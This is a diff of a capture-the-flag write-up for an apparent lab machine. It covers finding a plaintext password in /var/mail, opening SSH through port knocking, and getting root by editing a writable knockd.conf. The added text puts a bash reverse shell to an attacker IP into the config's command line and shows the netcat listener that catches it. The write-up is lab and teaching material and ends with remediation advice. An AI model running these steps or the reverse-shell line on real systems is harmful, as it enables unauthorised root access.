@@ -332,65 +332,95 @@ cat user.txt
 ***User Flag*** THM{****************************}
 
 
-## 🚪 3. Lateral Movement (Port Knocking)
+## Lateral Movement: `www-data` to `dev1` (Port Knocking)
 
-Local enumeration of `/var/mail` and `/etc/knockd.conf` revealed a port-knocking configuration required to open SSH (Port 22):
+### 1. Internal Enumeration & Credential Discovery
+While enumerating the system as `www-data`, checking the local mail directory (`/var/mail`) revealed a mail file for the user `dev1` containing a plaintext password. Additionally, inspecting `/etc/knockd.conf` uncovered a port knocking configuration controlling SSH access.
 
-```ini
-[openSSH]
-sequence = 5020,6120,7340
-seq_timeout = 15
-command = /sbin/iptables -I INPUT -s %IP% -p tcp --dport 22 -j ACCEPT
-tcpflags = syn
-```
-
-### Pivoting to `dev2` and `dev1`
-* Running `su dev2` required no password, granting access to `/home/dev2/user.txt` (**User Flag**).
-* Further enumeration uncovered `dev1`'s SSH private key (`id_rsa`).
-* Executed the port-knocking sequence to unlock SSH and logged in as `dev1`:
 ```bash
-knock <TARGET_IP> 5020:tcp 6120:tcp 7340:tcp
-ssh -i id_rsa dev1@incognito.com
+cd /var/mail
+cat dev1
+cat /etc/knockd.conf
 ```
+
+* **Discovered Password (`dev1`):** `dc647eb65e6711e155375218212b3964`
+* **OpenSSH Knock Sequence:** `5020, 6120, 7340`
+
+![Enumerating /var/mail/dev1 and /etc/knockd.conf](PoC/figure_mail_knockd.png)
+*Figure 1: Retrieving the `dev1` password from `/var/mail/dev1` and identifying the port knocking sequence in `/etc/knockd.conf`.*
 
 ---
 
-## 👑 4. Privilege Escalation (Root)
+### 2. Triggering Port Knocking & SSH Access
+Using `nmap` from the Kali machine, SYN packets were sent sequentially to ports `5020`, `6120`, and `7340` to instruct `iptables` to open port `22` for our IP address, followed immediately by an SSH login as `dev1`.
 
-Checking `sudo` permissions for `dev1`:
+```bash
+for x in 5020 6120 7340; do nmap -Pn -sS --max-retries 0 -p \$x incognito.com; done && ssh dev1@incognito.com
+```
+
+![Executing port knocking sequence with Nmap and connecting via SSH](PoC/figure_port_knocking_ssh.png)
+*Figure 2: Executing the port knocking sequence with Nmap to open SSH and authenticating as `dev1`.*
+
+---
+
+## Privilege Escalation: `dev1` to `root`
+
+### 1. Sudo Privileges Enumeration
+Once logged in as `dev1`, running `sudo -l` revealed that the user is permitted to execute `/etc/init.d/knockd` as `root`.
+
 ```bash
 sudo -l
 ```
-The output showed that `dev1` can restart the `knockd` service as `root` without a password. Additionally, `/etc/knockd.conf` had write permissions enabled for `dev1`.
 
-### Modifying `knockd.conf`
-The `command` directive under `[openSSH]` in `/etc/knockd.conf` was modified to set the SUID bit on `/bin/bash`:
-
-```ini
-[openSSH]
-sequence = 5020,6120,7340
-seq_timeout = 15
-command = chmod +s /bin/bash
-tcpflags = syn
-```
-
-### Escalating to Root
-1. Restart the `knockd` service to apply the updated configuration:
-   ```bash
-   sudo /usr/sbin/service knockd restart
-   ```
-2. Trigger the knock sequence again from the local machine:
-   ```bash
-   knock <TARGET_IP> 5020:tcp 6120:tcp 7340:tcp
-   ```
-3. Spawn a privileged root shell on the target and retrieve `/root/root.txt` (**Root Flag**):
-   ```bash
-   /bin/bash -p
-   ```
+![Checking sudo privileges for user dev1](PoC/figure_dev1_sudo.png)
+*Figure 3: Output of `sudo -l` confirming `dev1` can run `/etc/init.d/knockd` with root privileges.*
 
 ---
 
-## 🛡️ 5. Remediation & Defensive Takeaways
-* **Avoid Untrusted Deserialization:** Never pass user-controlled input to Python's `pickle.loads()`. Use safe, data-only serialization formats like `JSON`.
-* **Sanitize File Uploads:** Strip directory traversal sequences (`../`) from uploaded filenames and enforce strict allowlists for file extensions and storage paths.
-* **Enforce Least Privilege:** Restrict write permissions on system service configurations like `/etc/knockd.conf` strictly to the `root` user.
+### 2. Abusing `knockd.conf` for Command Execution
+Because `/etc/knockd.conf` was writable by `dev1` (or the `knockd` group) and the `knockd` service runs as `root`, the `[openSSH]` command directive was modified to execute a reverse shell pointing back to the attacker machine (`192.168.132.225`) on port `5555`.
+
+```ini
+[openSSH]
+        sequence    = 5020,6120,7340
+        seq_timeout = 15
+        command     = bash -c '/bin/bash -i >& /dev/tcp/192.168.132.225/5555 0>&1'
+        tcpflags    = syn
+```
+
+![Modifying /etc/knockd.conf with a bash reverse shell payload](PoC/figure_knockd_payload.png)
+*Figure 4: Injecting a Bash reverse shell payload into the `[openSSH]` section of `/etc/knockd.conf`.*
+
+---
+
+### 3. Restarting Service & Capturing the Root Flag
+To apply the malicious configuration, the `knockd` service was restarted using `sudo`. After starting a Netcat listener on port `5555`, triggering the port knock sequence again executed the payload as `root`.
+
+**On Target (`dev1`):**
+```bash
+sudo /etc/init.d/knockd restart
+```
+
+**On Attacker (Kali):**
+```bash
+nc -lvnp 5555
+```
+*(In a separate terminal)*
+```bash
+knock incognito.com 5020 6120 7340
+```
+
+Once the reverse shell connected, the root flag was retrieved from `/root/root.txt`:
+```bash
+cd /root && cat root.txt
+```
+
+![Triggering root reverse shell via knock and capturing root.txt](PoC/figure_root_shell_flag.png)
+*Figure 5: Triggering the modified knock sequence to obtain a `root` shell and read `root.txt`.*
+
+---
+
+## Remediation & Defensive Recommendations
+* **Avoid Plaintext Credentials in Mail:** Remove sensitive credentials from local mail spools (`/var/mail`) and enforce password resets via secure out-of-band channels.
+* **Restrict Configuration File Permissions:** Ensure `/etc/knockd.conf` is owned by `root:root` with `600` (`-rw-------`) permissions so non-root users cannot modify executed commands.
+* **Principle of Least Privilege:** Avoid granting `sudo` permissions to restart daemons that parse user-writable configuration files.
